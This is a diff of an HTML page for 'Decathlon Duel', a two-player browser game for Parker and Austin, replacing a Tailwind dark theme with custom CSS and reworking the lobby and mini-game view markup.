@@ -1,640 +1,544 @@
 <!DOCTYPE html>
-<html class="dark" lang="en">
+<html lang="en">
 <head>
-    <meta charset="utf-8"/>
-    <meta content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no" name="viewport"/>
-    <title>Parker & Austin: Decathlon Duel</title>
-    <script src="https://cdn.tailwindcss.com?plugins=forms,container-queries"></script>
-    <script src="https://unpkg.com/peerjs@1.5.2/dist/peerjs.min.js"></script>
-    <link href="https://fonts.googleapis.com/css2?family=Anybody:ital,wght@0,400;0,700;0,800;0,900;1,900&family=Sora:wght@400;600;700&family=Space+Grotesk:wght@700&display=swap" rel="stylesheet"/>
-    <link href="https://fonts.googleapis.com/css2?family=Material+Symbols+Outlined:wght,FILL@100..700,0..1&display=swap" rel="stylesheet"/>
-    <script id="tailwind-config">
-      tailwind.config = {
-        darkMode: "class",
-        theme: {
-          extend: {
-            "colors": {
-                "on-surface-variant": "#b9cacb", "surface-tint": "#00dbe9", "on-primary": "#00363a", "primary": "#dbfcff", "error": "#ffb4ab", "surface-container-high": "#2a2a2a", "secondary-container": "#ff4b89", "background": "#131313", "surface-dim": "#131313", "outline": "#849495", "surface-container": "#201f1f", "surface-container-highest": "#353534", "secondary": "#ffb1c3", "on-surface": "#e5e2e1", "primary-fixed-dim": "#00dbe9", "surface": "#131313", "primary-container": "#00f0ff", "outline-variant": "#3b494b", "surface-container-low": "#1c1b1b", "on-background": "#e5e2e1", "surface-variant": "#353534", "surface-bright": "#3a3939"
-            },
-            "borderRadius": { "DEFAULT": "0.25rem", "lg": "0.5rem", "xl": "0.75rem", "full": "9999px" },
-            "spacing": { "gutter": "12px", "container-margin": "20px" },
-            "fontFamily": { "body-md": ["sora"], "display-race": ["anybody"], "headline-md": ["anybody"], "label-caps": ["spaceGrotesk"], "stat-value": ["anybody"], "body-lg": ["sora"] },
-          }
-        }
-      }
-    </script>
-    <style>
-        .material-symbols-outlined { font-variation-settings: 'FILL' 0, 'wght' 400, 'GRAD' 0, 'opsz' 24; }
-        .glass-stroke { border: 1px solid rgba(185, 202, 203, 0.2); }
-        .accent-glow-blue { box-shadow: 0 0 16px rgba(0, 219, 233, 0.4); }
-        .accent-glow-pink { box-shadow: 0 0 16px rgba(255, 75, 137, 0.4); }
-        .bg-noise { background-image: url(https://lh3.googleusercontent.com/aida-public/AB6AXuAUC3NYjnL-DyCF8-glaJkJIxQhfO2fNr4hIVFUBmBETFn7mjhJYcLvBLSnakL0a1TgC7Dqf5XG_zRwAC6Wstwjoefup2dCpVmXm2de41MUjOzjyOTwfQ98YYE2RBSkOgFnk_qBcrpCJflRmVciCmmbaqVOk3oyqy70jLf8rqRUcYOaNG4QZAO0d6vBGCJ3Ok2OmNCM7GhKnFZ1VlwZvj5L1DCECbrPcg-LvTR7dyXgsuAItp-3Ol8-tFsA-VbiVin9n4CX-aklr1d0) }
-        body { min-height: 100dvh; }
-        .screen { display: none; }
-        .screen.active { display: flex; }
-        @keyframes pulse-ring { 0% { transform: scale(1); opacity: 0.2; } 100% { transform: scale(1.5); opacity: 0; } }
-        .animate-pulse-ring { animation: pulse-ring 2s cubic-bezier(0.4, 0, 0.6, 1) infinite; }
-        input::-webkit-outer-spin-button, input::-webkit-inner-spin-button { -webkit-appearance: none; margin: 0; }
-        .grid-target { transition: all 0.1s ease-out; }
-        .grid-target:active { transform: scale(0.9); }
-    </style>
+<meta charset="utf-8"/>
+<meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+<title>Decathlon Duel — Parker &amp; Austin</title>
+<link rel="preconnect" href="https://fonts.googleapis.com"/>
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin/>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&family=JetBrains+Mono:wght@500;700&display=swap" rel="stylesheet"/>
+<style>
+:root {
+  --bg: #0b0c0e;
+  --surface: #141619;
+  --surface-2: #1a1d21;
+  --border: #23262b;
+  --text: #e8eaed;
+  --muted: #9aa0a6;
+  --faint: #5f6368;
+  --parker: #5ac8fa;
+  --austin: #ff6b9d;
+  --good: #34d399;
+  --bad: #f87171;
+  --warn: #fbbf24;
+  --radius: 12px;
+}
+* { box-sizing: border-box; margin: 0; padding: 0; }
+html, body { height: 100%; }
+body {
+  background: var(--bg);
+  color: var(--text);
+  font-family: 'Inter', -apple-system, BlinkMacSystemFont, 'Segoe UI', sans-serif;
+  font-size: 15px;
+  line-height: 1.5;
+  -webkit-font-smoothing: antialiased;
+}
+button { font: inherit; cursor: pointer; }
+input { font: inherit; }
+.hidden { display: none !important; }
+
+/* ---------- layout ---------- */
+#app { min-height: 100dvh; display: flex; flex-direction: column; }
+header {
+  display: flex; align-items: center; justify-content: space-between;
+  padding: 14px 24px; border-bottom: 1px solid var(--border);
+  position: sticky; top: 0; background: rgba(11,12,14,.85); backdrop-filter: blur(12px);
+  z-index: 50;
+}
+.wordmark { font-weight: 800; letter-spacing: -.02em; font-size: 17px; }
+.wordmark span { color: var(--muted); font-weight: 500; }
+.header-right { display: flex; align-items: center; gap: 14px; }
+.score-pill {
+  display: flex; align-items: center; gap: 8px;
+  background: var(--surface); border: 1px solid var(--border);
+  border-radius: 999px; padding: 4px 14px; font-weight: 700; font-size: 14px;
+}
+.score-pill .p { color: var(--parker); } .score-pill .a { color: var(--austin); }
+.score-pill .dash { color: var(--faint); }
+.conn { display: flex; align-items: center; gap: 7px; font-size: 12px; color: var(--muted); }
+.conn .dot { width: 8px; height: 8px; border-radius: 50%; background: var(--faint); }
+.conn.on .dot { background: var(--good); }
+.conn.off .dot { background: var(--bad); }
+main { flex: 1; display: flex; flex-direction: column; width: 100%; max-width: 1080px; margin: 0 auto; padding: 32px 24px 48px; }
+
+/* ---------- shared ---------- */
+.card {
+  background: var(--surface); border: 1px solid var(--border);
+  border-radius: var(--radius); padding: 24px;
+}
+.btn {
+  border: 1px solid var(--border); background: var(--surface-2); color: var(--text);
+  border-radius: 10px; padding: 10px 18px; font-weight: 600; font-size: 14px;
+  transition: background .15s, border-color .15s, transform .05s;
+}
+.btn:hover { background: #22262b; }
+.btn:active { transform: scale(.98); }
+.btn:disabled { opacity: .4; cursor: not-allowed; }
+.btn.primary { background: var(--text); color: var(--bg); border-color: var(--text); }
+.btn.primary:hover { background: #fff; }
+.btn.parker { background: rgba(90,200,250,.12); border-color: rgba(90,200,250,.4); color: var(--parker); }
+.btn.austin { background: rgba(255,107,157,.12); border-color: rgba(255,107,157,.4); color: var(--austin); }
+.btn.danger { background: rgba(248,113,113,.1); border-color: rgba(248,113,113,.35); color: var(--bad); }
+.input {
+  background: var(--surface-2); border: 1px solid var(--border); color: var(--text);
+  border-radius: 10px; padding: 10px 14px; font-size: 15px; width: 100%;
+  outline: none; transition: border-color .15s;
+}
+.input:focus { border-color: var(--faint); }
+.label { font-size: 11px; font-weight: 600; letter-spacing: .08em; text-transform: uppercase; color: var(--muted); }
+.muted { color: var(--muted); }
+.toast-area { position: fixed; bottom: 20px; left: 50%; transform: translateX(-50%); z-index: 200; display: flex; flex-direction: column; gap: 8px; align-items: center; }
+.toast {
+  background: var(--surface-2); border: 1px solid var(--border); color: var(--text);
+  padding: 10px 18px; border-radius: 10px; font-size: 14px; font-weight: 500;
+  animation: toast-in .2s ease-out;
+}
+.toast.err { border-color: rgba(248,113,113,.5); color: var(--bad); }
+@keyframes toast-in { from { opacity: 0; transform: translateY(8px); } }
+
+/* ---------- lobby ---------- */
+#lobby { display: flex; flex-direction: column; gap: 28px; }
+.lobby-head { text-align: center; }
+.lobby-head h1 { font-size: 30px; font-weight: 800; letter-spacing: -.03em; }
+.lobby-head p { color: var(--muted); margin-top: 4px; }
+.identity { display: flex; flex-direction: column; gap: 14px; align-items: center; }
+.seg { display: inline-flex; background: var(--surface); border: 1px solid var(--border); border-radius: 12px; padding: 4px; gap: 4px; }
+.seg button {
+  border: none; background: transparent; color: var(--muted); font-weight: 600;
+  padding: 9px 26px; border-radius: 9px; transition: all .15s;
+}
+.seg button.sel-p { background: rgba(90,200,250,.15); color: var(--parker); }
+.seg button.sel-a { background: rgba(255,107,157,.15); color: var(--austin); }
+#code-row { display: flex; gap: 10px; align-items: center; }
+#code-input { width: 130px; text-align: center; letter-spacing: .3em; font-family: 'JetBrains Mono', monospace; }
+#connect-btn { min-width: 160px; }
+.players-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 20px; }
+.player-card { display: flex; flex-direction: column; gap: 12px; position: relative; overflow: hidden; }
+.player-card .top { display: flex; align-items: center; justify-content: space-between; }
+.player-card h3 { font-size: 17px; font-weight: 700; }
+.player-card.parker { border-top: 2px solid var(--parker); }
+.player-card.austin { border-top: 2px solid var(--austin); }
+.status-line { display: flex; align-items: center; gap: 8px; font-size: 13px; color: var(--muted); }
+.status-line .dot { width: 9px; height: 9px; border-radius: 50%; background: var(--faint); }
+.status-line.online .dot { background: var(--good); animation: pulse 2s infinite; }
+.status-line.duel .dot { background: var(--warn); }
+@keyframes pulse { 0%,100% { opacity: 1; } 50% { opacity: .45; } }
+.you-tag { font-size: 11px; font-weight: 700; color: var(--muted); border: 1px solid var(--border); padding: 2px 8px; border-radius: 999px; }
+
+/* invite modal */
+#invite-overlay {
+  position: fixed; inset: 0; z-index: 150; display: flex; align-items: center; justify-content: center;
+  background: rgba(0,0,0,.6); backdrop-filter: blur(4px);
+}
+#invite-card { width: min(400px, calc(100vw - 40px)); text-align: center; display: flex; flex-direction: column; gap: 16px; }
+#invite-card h3 { font-size: 19px; font-weight: 700; }
+#invite-card .row { display: flex; gap: 10px; }
+#invite-card .row .btn { flex: 1; }
+
+/* ---------- duel ---------- */
+#duel { display: flex; flex-direction: column; gap: 20px; flex: 1; }
+.mission-bar { display: flex; align-items: center; justify-content: space-between; gap: 16px; flex-wrap: wrap; }
+.mission-info { display: flex; align-items: center; gap: 12px; }
+.mission-info .round { font-size: 12px; font-weight: 700; letter-spacing: .08em; text-transform: uppercase; color: var(--muted); }
+.mission-info .game-name { font-size: 20px; font-weight: 800; letter-spacing: -.02em; }
+.series-progress { display: flex; gap: 6px; }
+.series-progress .tick { width: 22px; height: 6px; border-radius: 3px; background: var(--surface-2); border: 1px solid var(--border); }
+.series-progress .tick.done-p { background: var(--parker); border-color: var(--parker); }
+.series-progress .tick.done-a { background: var(--austin); border-color: var(--austin); }
+.series-progress .tick.current { border-color: var(--muted); }
+#stage { flex: 1; display: flex; flex-direction: column; }
+.game-view { flex: 1; display: none; flex-direction: column; align-items: center; justify-content: center; gap: 26px; }
+.game-view.active { display: flex; }
+.vs-row { display: flex; gap: 32px; align-items: center; justify-content: center; flex-wrap: wrap; }
+.mini-score { text-align: center; min-width: 120px; }
+.mini-score .name { font-size: 12px; font-weight: 700; letter-spacing: .06em; text-transform: uppercase; }
+.mini-score .val { font-size: 40px; font-weight: 800; font-family: 'JetBrains Mono', monospace; }
+.mini-score.p .name, .mini-score.p .val { color: var(--parker); }
+.mini-score.a .name, .mini-score.a .val { color: var(--austin); }
+
+/* math */
+.math-problem { font-size: 64px; font-weight: 800; font-family: 'JetBrains Mono', monospace; letter-spacing: -.02em; }
+.opts-grid { display: grid; grid-template-columns: repeat(2, minmax(120px, 1fr)); gap: 12px; width: min(420px, 100%); }
+.opts-grid button {
+  padding: 18px; font-size: 22px; font-weight: 700; font-family: 'JetBrains Mono', monospace;
+  background: var(--surface); border: 1px solid var(--border); border-radius: var(--radius); color: var(--text);
+  transition: all .12s;
+}
+.opts-grid button:hover:not(:disabled) { border-color: var(--muted); background: var(--surface-2); }
+.opts-grid button:disabled { opacity: .35; cursor: not-allowed; }
+.opts-grid.wide { grid-template-columns: repeat(3, minmax(110px, 1fr)); }
+.locked-note { color: var(--bad); font-size: 13px; font-weight: 600; min-height: 20px; }
+@keyframes shake { 0%,100%{transform:translateX(0)} 25%{transform:translateX(-6px)} 75%{transform:translateX(6px)} }
+.shake { animation: shake .3s; }
+
+/* timing */
+.timer-display { font-size: 96px; font-weight: 800; font-family: 'JetBrains Mono', monospace; letter-spacing: -.03em; }
+.timer-target { color: var(--muted); font-size: 14px; }
+#timing-stops { display: flex; gap: 40px; }
+.stop-chip { text-align: center; }
+.stop-chip .t { font-size: 26px; font-weight: 700; font-family: 'JetBrains Mono', monospace; }
+
+/* word */
+.scramble-row { display: flex; gap: 8px; flex-wrap: wrap; justify-content: center; }
+.tile {
+  width: 52px; height: 60px; display: flex; align-items: center; justify-content: center;
+  background: var(--surface); border: 1px solid var(--border); border-radius: 10px;
+  font-size: 26px; font-weight: 700; text-transform: uppercase;
+}
+.word-form { display: flex; gap: 10px; width: min(360px, 100%); }
+
+/* number */
+.number-form { display: flex; gap: 10px; width: min(320px, 100%); }
+.hint-log { display: flex; flex-direction: column; gap: 8px; width: min(360px, 100%); max-height: 220px; overflow-y: auto; }
+.hint-row {
+  display: flex; align-items: center; justify-content: space-between;
+  background: var(--surface); border: 1px solid var(--border); border-radius: 10px; padding: 8px 14px;
+  font-family: 'JetBrains Mono', monospace; font-size: 14px;
+}
+.hint-row .dir { font-weight: 700; }
+.hint-row .dir.hi { color: var(--warn); } .hint-row .dir.lo { color: var(--parker); }
+.range-bar { width: min(420px, 100%); height: 8px; background: var(--surface-2); border-radius: 4px; position: relative; border: 1px solid var(--border); }
+
+/* trivia */
+.trivia-card { width: min(680px, 100%); display: flex; flex-direction: column; gap: 18px; }
+.ep-tag { align-self: flex-start; font-size: 11px; font-weight: 700; letter-spacing: .1em; color: var(--muted); border: 1px solid var(--border); border-radius: 999px; padding: 3px 10px; }
+.trivia-q { font-size: 22px; font-weight: 700; letter-spacing: -.01em; }
+.trivia-form { display: flex; gap: 10px; }
+
+/* code break */
+.code-palette { display: flex; gap: 10px; justify-content: center; flex-wrap: wrap; }
+.swatch { width: 46px; height: 46px; border-radius: 10px; border: 2px solid transparent; transition: transform .1s; }
+.swatch:hover { transform: scale(1.1); }
+.guess-slots { display: flex; gap: 10px; justify-content: center; }
+.slot { width: 46px; height: 46px; border-radius: 10px; border: 2px dashed var(--border); }
+.guess-history { display: flex; flex-direction: column; gap: 8px; width: min(520px, 100%); max-height: 240px; overflow-y: auto; }
+.gh-row { display: flex; align-items: center; gap: 10px; background: var(--surface); border: 1px solid var(--border); border-radius: 10px; padding: 7px 12px; }
+.gh-row .who { font-size: 11px; font-weight: 700; width: 52px; }
+.gh-row .who.p { color: var(--parker); } .gh-row .who.a { color: var(--austin); }
+.gh-peg { width: 14px; height: 14px; border-radius: 50%; }
+.gh-peg.exact { background: var(--good); } .gh-peg.near { background: var(--warn); } .gh-peg.miss { background: var(--surface-2); border: 1px solid var(--border); }
+.attempts-line { display: flex; gap: 24px; font-size: 13px; }
+
+/* mines */
+.mine-board { display: grid; grid-template-columns: repeat(5, 56px); gap: 6px; }
+.mine-cell {
+  width: 56px; height: 56px; border-radius: 10px; border: 1px solid var(--border);
+  background: var(--surface-2); display: flex; align-items: center; justify-content: center;
+  font-weight: 700; font-size: 18px; transition: background .1s; user-select: none;
+}
+.mine-cell:hover:not(.open) { background: #22262b; }
+.mine-cell.open { background: var(--bg); cursor: default; }
+.mine-cell.mine { background: rgba(248,113,113,.25); }
+.mine-cell .flag { font-size: 16px; }
+.n1{color:#5ac8fa}.n2{color:#34d399}.n3{color:#fbbf24}.n4{color:#f87171}.n5{color:#c084fc}.n6{color:#22d3ee}.n7{color:#e8eaed}.n8{color:#9aa0a6}
+.mine-progress { display: flex; gap: 28px; font-size: 13px; }
+.progress-track { width: 120px; height: 6px; background: var(--surface-2); border-radius: 3px; border: 1px solid var(--border); overflow: hidden; }
+.progress-fill { height: 100%; border-radius: 3px; }
+
+/* typing */
+.type-wrap { width: min(760px, 100%); display: flex; flex-direction: column; gap: 16px; }
+.type-meta { display: flex; justify-content: space-between; font-size: 13px; color: var(--muted); font-family: 'JetBrains Mono', monospace; }
+.type-words {
+  background: var(--surface); border: 1px solid var(--border); border-radius: var(--radius);
+  padding: 22px; font-size: 22px; line-height: 1.9; font-family: 'JetBrains Mono', monospace;
+  min-height: 150px; cursor: text; position: relative;
+}
+.type-words .w { margin-right: 14px; display: inline-block; }
+.type-words .c { color: var(--faint); }
+.type-words .c.ok { color: var(--text); }
+.type-words .c.bad { color: var(--bad); text-decoration: underline; }
+.type-words .w.cur { border-bottom: 2px solid var(--muted); }
+.type-live { display: flex; gap: 28px; font-family: 'JetBrains Mono', monospace; font-size: 14px; }
+.type-live b { color: var(--text); }
+#type-hidden { position: absolute; opacity: 0; pointer-events: none; }
+.type-tests { display: flex; gap: 8px; }
+.type-tests .tt { padding: 4px 12px; border-radius: 999px; border: 1px solid var(--border); font-size: 12px; font-weight: 600; color: var(--muted); }
+.type-tests .tt.won-p { border-color: var(--parker); color: var(--parker); }
+.type-tests .tt.won-a { border-color: var(--austin); color: var(--austin); }
+
+/* connect four */
+.c4-board { display: grid; grid-template-columns: repeat(7, 60px); gap: 8px; background: var(--surface); border: 1px solid var(--border); border-radius: 16px; padding: 14px; }
+.c4-cell {
+  width: 60px; height: 60px; border-radius: 50%; background: var(--bg);
+  border: 1px solid var(--border); cursor: pointer; transition: all .12s;
+  display: flex; align-items: center; justify-content: center;
+}
+.c4-cell:hover { border-color: var(--muted); }
+.c4-cell .disc { width: 48px; height: 48px; border-radius: 50%; }
+.c4-cell .disc.Parker { background: var(--parker); }
+.c4-cell .disc.Austin { background: var(--austin); }
+.c4-cell.win-cell { box-shadow: inset 0 0 0 3px var(--good); }
+.c4-turn { font-size: 14px; font-weight: 600; }
+
+/* logo */
+.logo-frame {
+  width: 300px; height: 300px; border-radius: 20px; background: #fff;
+  border: 1px solid var(--border); overflow: hidden; position: relative;
+  display: flex; align-items: center; justify-content: center;
+}
+.logo-frame svg { width: 100%; height: 100%; transition: transform .8s ease, filter .8s ease; }
+.logo-stage { display: flex; gap: 8px; }
+.logo-stage .st { width: 10px; height: 10px; border-radius: 50%; background: var(--surface-2); border: 1px solid var(--border); }
+.logo-stage .st.on { background: var(--muted); }
+.logo-form { display: flex; gap: 10px; width: min(340px, 100%); }
+.answered-row { display: flex; gap: 24px; font-size: 13px; }
+
+/* overlays */
+.overlay {
+  position: fixed; inset: 0; z-index: 120; display: flex; align-items: center; justify-content: center;
+  background: rgba(5,6,7,.72); backdrop-filter: blur(6px);
+}
+.overlay .panel { width: min(440px, calc(100vw - 40px)); text-align: center; display: flex; flex-direction: column; gap: 14px; align-items: center; }
+#count-num { font-size: 130px; font-weight: 800; font-family: 'JetBrains Mono', monospace; }
+.overlay h2 { font-size: 26px; font-weight: 800; letter-spacing: -.02em; }
+.overlay .sub { color: var(--muted); font-size: 14px; }
+.overlay .detail { font-family: 'JetBrains Mono', monospace; font-size: 13px; color: var(--muted); }
+
+#version-badge { position: fixed; bottom: 10px; right: 14px; font-size: 11px; color: var(--faint); font-family: 'JetBrains Mono', monospace; }
+#version-badge a:hover { color: var(--muted); }
+
+@media (max-width: 720px) {
+  .players-grid { grid-template-columns: 1fr; }
+  .mine-board { grid-template-columns: repeat(5, 48px); }
+  .mine-cell { width: 48px; height: 48px; }
+  .c4-board { grid-template-columns: repeat(7, 44px); gap: 5px; padding: 10px; }
+  .c4-cell { width: 44px; height: 44px; }
+  .c4-cell .disc { width: 34px; height: 34px; }
+  .timer-display { font-size: 64px; }
+  .math-problem { font-size: 44px; }
+  main { padding: 20px 14px 40px; }
+}
+</style>
 </head>
-<body class="bg-background text-on-surface font-body-md overflow-x-hidden selection:bg-surface-tint/30">
-    <!-- Background -->
-    <div class="fixed inset-0 z-0 bg-[#080808] overflow-hidden">
-        <div class="absolute inset-0 bg-noise opacity-10"></div>
-        <div class="absolute top-[-10%] left-[-10%] w-[40%] h-[40%] bg-primary-fixed-dim/10 blur-[120px] rounded-full"></div>
-        <div class="absolute bottom-[-10%] right-[-10%] w-[50%] h-[50%] bg-secondary-container/10 blur-[150px] rounded-full"></div>
+<body>
+<div id="app">
+  <header>
+    <div class="wordmark">DECATHLON DUEL <span>· Parker &amp; Austin</span></div>
+    <div class="header-right">
+      <div id="header-score" class="score-pill hidden">
+        <span class="p" id="hs-p">0</span><span class="dash">—</span><span class="a" id="hs-a">0</span>
+      </div>
+      <div id="conn" class="conn off"><span class="dot"></span><span id="conn-text">offline</span></div>
     </div>
+  </header>
 
-    <!-- Header -->
-    <header class="fixed top-0 w-full z-50 bg-surface/60 backdrop-blur-xl border-b border-outline-variant/30 flex justify-between items-center px-4 h-16 shadow-[0_0_15px_rgba(0,219,233,0.3)]">
-        <div class="flex items-center gap-3">
-            <h1 class="font-display-race text-xl tracking-tighter text-primary-fixed-dim italic uppercase">DECATHLON DUEL</h1>
+  <main>
+    <!-- ============ LOBBY ============ -->
+    <section id="lobby">
+      <div class="lobby-head">
+        <h1>10-Game Gauntlet</h1>
+        <p>Pick your side. When your rival is online, invite them.</p>
+      </div>
+
+      <div class="card identity" id="identity-card">
+        <span class="label">Who are you?</span>
+        <div class="seg" id="name-seg">
+          <button id="seg-p" type="button">Parker</button>
+          <button id="seg-a" type="button">Austin</button>
         </div>
-        <div class="flex items-center gap-3">
-            <div id="tournament-score" class="flex gap-2 bg-surface-container-high px-3 py-1 rounded-lg border border-outline-variant/30">
-                <span id="score-p1" class="font-stat-value text-primary-fixed-dim">0</span>
-                <span class="text-on-surface-variant/40">—</span>
-                <span id="score-p2" class="font-stat-value text-secondary">0</span>
-            </div>
-            <div id="connection-status" class="text-secondary font-label-caps text-[10px] px-2 py-0.5 rounded-full border border-secondary/30 bg-secondary/10 uppercase tracking-widest">OFFLINE</div>
+        <div id="code-row" class="hidden">
+          <input id="code-input" class="input" type="password" inputmode="numeric" maxlength="4" placeholder="••••" autocomplete="off"/>
         </div>
-    </header>
+        <button id="connect-btn" class="btn primary" type="button">Connect</button>
+        <div id="lobby-status" class="muted" style="font-size:13px;min-height:20px;"></div>
+      </div>
 
-    <!-- Setup Screen -->
-    <main id="setup-screen" class="screen active relative z-10 pt-24 pb-32 px-4 flex flex-col gap-8 min-h-screen">
-        <section class="text-center">
-            <h2 class="font-display-race text-4xl italic text-primary mb-2">10-GAME GAUNTLET</h2>
-            <p class="font-label-caps text-[10px] text-surface-tint tracking-widest uppercase">Select Player & Connect</p>
-        </section>
-
-        <section class="flex flex-col gap-2">
-            <label class="font-label-caps text-[10px] text-on-surface-variant uppercase ml-2">PLAYER SELECT</label>
-            <select id="playerSelect" class="w-full h-14 bg-surface-container/60 border border-glass-stroke rounded-xl px-6 font-body-lg text-primary focus:outline-none focus:ring-2 focus:ring-surface-tint/50">
-                <option value="Parker">Parker (Electric Blue)</option>
-                <option value="Austin">Austin (Hot Pink)</option>
-            </select>
-        </section>
-
-        <section class="grid grid-cols-1 md:grid-cols-2 gap-6">
-            <div class="bg-surface-container/60 backdrop-blur-2xl p-6 rounded-xl border border-glass-stroke accent-glow-blue flex flex-col gap-4">
-                <h3 class="font-headline-md text-on-surface uppercase italic">Host</h3>
-                <button id="hostBtn" class="h-14 bg-surface-tint text-on-primary font-label-caps rounded-xl shadow-[0_0_20px_rgba(0,219,233,0.4)] uppercase tracking-widest">CREATE ROOM</button>
-                <div id="host-code-display" class="hidden flex flex-col items-center gap-2 p-4 bg-surface-container-highest/40 rounded-xl border border-glass-stroke">
-                    <span class="font-label-caps text-[10px] text-on-surface-variant uppercase">ROOM CODE</span>
-                    <div class="flex gap-2">
-                        <div id="code-1" class="w-12 h-16 bg-surface-container-high border-2 border-surface-tint rounded-lg flex items-center justify-center text-3xl font-display-race">-</div>
-                        <div id="code-2" class="w-12 h-16 bg-surface-container-high border-2 border-surface-tint rounded-lg flex items-center justify-center text-3xl font-display-race">-</div>
-                        <div id="code-3" class="w-12 h-16 bg-surface-container-high border-2 border-surface-tint rounded-lg flex items-center justify-center text-3xl font-display-race">-</div>
-                        <div id="code-4" class="w-12 h-16 bg-surface-container-high border-2 border-surface-tint rounded-lg flex items-center justify-center text-3xl font-display-race">-</div>
-                    </div>
-                </div>
+      <div id="players-area" class="hidden" style="display:flex;flex-direction:column;gap:20px;">
+        <div class="players-grid">
+          <div class="card player-card parker">
+            <div class="top">
+              <h3 style="color:var(--parker)">Parker</h3>
+              <span class="you-tag hidden" id="you-p">you</span>
             </div>
+            <div class="status-line" id="status-p"><span class="dot"></span><span>offline</span></div>
+            <button class="btn parker invite-btn hidden" id="invite-p" type="button">Invite to duel</button>
+          </div>
+          <div class="card player-card austin">
+            <div class="top">
+              <h3 style="color:var(--austin)">Austin</h3>
+              <span class="you-tag hidden" id="you-a">you</span>
+            </div>
+            <div class="status-line" id="status-a"><span class="dot"></span><span>offline</span></div>
+            <button class="btn austin invite-btn hidden" id="invite-a" type="button">Invite to duel</button>
+          </div>
+        </div>
+        <div class="card" style="text-align:center">
+          <span class="label">Tonight's lineup</span>
+          <p class="muted" style="margin-top:8px;font-size:13px" id="lineup"></p>
+        </div>
+      </div>
+    </section>
 
-            <div class="bg-surface-container/60 backdrop-blur-2xl p-6 rounded-xl border border-glass-stroke accent-glow-pink flex flex-col gap-4">
-                <h3 class="font-headline-md text-on-surface uppercase italic">Join</h3>
-                <div class="flex justify-center gap-2">
-                    <input type="number" id="input-code-1" class="w-12 h-16 bg-surface-container-high border-2 border-outline-variant rounded-lg text-center font-display-race text-3xl text-secondary focus:border-secondary focus:outline-none" placeholder="0"/>
-                    <input type="number" id="input-code-2" class="w-12 h-16 bg-surface-container-high border-2 border-outline-variant rounded-lg text-center font-display-race text-3xl text-secondary focus:border-secondary focus:outline-none" placeholder="0"/>
-                    <input type="number" id="input-code-3" class="w-12 h-16 bg-surface-container-high border-2 border-outline-variant rounded-lg text-center font-display-race text-3xl text-secondary focus:border-secondary focus:outline-none" placeholder="0"/>
-                    <input type="number" id="input-code-4" class="w-12 h-16 bg-surface-container-high border-2 border-outline-variant rounded-lg text-center font-display-race text-3xl text-secondary focus:border-secondary focus:outline-none" placeholder="0"/>
-                </div>
-                <button id="joinBtn" class="h-14 bg-secondary text-on-secondary font-label-caps rounded-xl shadow-[0_0_20px_rgba(255,75,137,0.4)] uppercase tracking-widest">JOIN ROOM</button>
-            </div>
-        </section>
-        <div id="status" class="text-center font-label-caps text-[12px] text-on-surface-variant/60 uppercase">Awaiting player input...</div>
-    </main>
+    <!-- ============ DUEL ============ -->
+    <section id="duel" class="hidden">
+      <div class="mission-bar">
+        <div class="mission-info">
+          <span class="round" id="round-label">Round 1 / 10</span>
+          <span class="game-name" id="game-name">—</span>
+        </div>
+        <div class="series-progress" id="series-progress"></div>
+      </div>
 
-    <!-- Race Screen -->
-    <main id="race-screen" class="screen relative z-10 flex flex-col h-screen pt-24 pb-20 px-4 overflow-hidden">
-        <div class="flex justify-between items-end mb-4">
-            <div class="space-y-1">
-                <span class="font-label-caps text-[10px] text-on-surface-variant uppercase tracking-widest">MISSION</span>
-                <div class="flex items-center gap-2 bg-surface-container-high/60 backdrop-blur-md px-3 py-1 rounded-lg border border-outline-variant/30 text-primary">
-                    <span id="game-icon" class="material-symbols-outlined text-[14px]">sports_esports</span>
-                    <span id="game-title" class="font-label-caps text-xs uppercase tracking-tight">Speed Tap</span>
-                </div>
-            </div>
-            <div class="text-right">
-                <span class="font-label-caps text-[10px] text-on-surface-variant uppercase tracking-widest">PROGRESS</span>
-                <span id="game-progress" class="font-stat-value text-xl text-on-surface">1 / 10</span>
-            </div>
+      <div id="stage">
+        <!-- math -->
+        <div class="game-view" id="view-math">
+          <div class="vs-row">
+            <div class="mini-score p"><div class="name">Parker</div><div class="val" id="math-p">0</div></div>
+            <div class="math-problem" id="math-q">…</div>
+            <div class="mini-score a"><div class="name">Austin</div><div class="val" id="math-a">0</div></div>
+          </div>
+          <div class="opts-grid" id="math-opts"></div>
+          <div class="locked-note" id="math-lock"></div>
         </div>
 
-        <div id="game-container" class="relative flex-1 flex flex-col justify-center min-h-0">
-            <!-- View: Tapping -->
-            <div id="view-tapping" class="space-y-8">
-                <div class="space-y-2">
-                    <div class="flex justify-between text-primary-fixed-dim italic text-xs font-display-race">
-                        <span>PARKER</span><span id="scoreParker">0</span>
-                    </div>
-                    <div class="h-2 w-full bg-surface-container-lowest rounded-full p-0.5">
-                        <div id="fillParker" class="h-full bg-primary-container rounded-full transition-all duration-300" style="width: 0%"></div>
-                    </div>
-                </div>
-                
-                <div id="rope-view" class="hidden space-y-4">
-                    <div class="relative h-4 w-full bg-surface-container-high rounded-full overflow-hidden border border-glass-stroke">
-                        <div class="absolute left-1/2 -translate-x-1/2 w-1 h-full bg-white/40 z-10"></div>
-                        <div id="rope-indicator" class="absolute top-0 left-1/2 w-8 h-full bg-secondary-container -translate-x-1/2 transition-all duration-300"></div>
-                    </div>
-                </div>
-
-                <div class="flex justify-center py-4 relative">
-                    <button id="tapBtn" class="relative z-10 w-40 h-40 rounded-full bg-surface-container-high border-4 border-outline-variant/50 shadow-2xl flex items-center justify-center active:scale-90 transition-transform">
-                        <span id="tapBtnText" class="font-display-race text-2xl text-on-surface italic uppercase">TAP!</span>
-                    </button>
-                </div>
-
-                <div class="space-y-2">
-                    <div class="flex justify-between text-secondary-container italic text-xs font-display-race">
-                        <span id="scoreAustin">0</span><span>AUSTIN</span>
-                    </div>
-                    <div class="h-2 w-full bg-surface-container-lowest rounded-full p-0.5">
-                        <div id="fillAustin" class="h-full ml-auto bg-secondary-container rounded-full transition-all duration-300" style="width: 0%"></div>
-                    </div>
-                </div>
-            </div>
-
-            <!-- View: Reaction -->
-            <div id="view-reaction" class="hidden flex flex-col items-center justify-center">
-                <div id="reaction-box" class="w-full max-w-xs aspect-square rounded-3xl border-4 border-white/10 flex items-center justify-center transition-colors">
-                    <span id="reaction-text" class="font-display-race text-4xl italic text-white uppercase">WAIT...</span>
-                </div>
-            </div>
-
